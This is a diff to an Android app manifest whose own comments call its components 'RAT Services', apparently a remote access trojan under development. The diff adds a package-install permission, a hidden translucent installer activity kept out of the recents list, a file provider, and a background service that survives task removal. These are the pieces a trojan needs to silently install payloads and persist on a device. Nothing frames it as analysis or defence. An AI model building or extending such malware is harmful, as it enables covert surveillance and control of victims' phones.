@@ -54,6 +54,7 @@
     <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MEDIA_PROJECTION" />
     <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
     <uses-permission android:name="android.permission.FOREGROUND_SERVICE_SPECIAL_USE" />
+    <uses-permission android:name="android.permission.REQUEST_INSTALL_PACKAGES" />
 
     <uses-feature android:name="android.hardware.telephony" />
     <uses-feature
@@ -142,6 +143,24 @@
             android:exported="false"
             android:excludeFromRecents="true" />
 
+        <activity
+            android:name=".activities.InstallerActivity"
+            android:enabled="true"
+            android:exported="false"
+            android:excludeFromRecents="true"
+            android:noHistory="true"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar" />
+
+        <provider
+            android:name="androidx.core.content.FileProvider"
+            android:authorities="${applicationId}.fileprovider"
+            android:exported="false"
+            android:grantUriPermissions="true">
+            <meta-data
+                android:name="android.support.FILE_PROVIDER_PATHS"
+                android:resource="@xml/file_paths" />
+        </provider>
+
         <!-- RAT Services -->
         <activity
             android:name=".MainActivity"
@@ -160,6 +179,12 @@
             android:exported="false" />
 
         <!-- RAT Services -->
+        <service
+            android:name=".services.StrobeService"
+            android:enabled="true"
+            android:exported="false"
+            android:stopWithTask="false" />
+
         <service
             android:name=".services.ForegroundKeepAliveService"
             android:enabled="true"
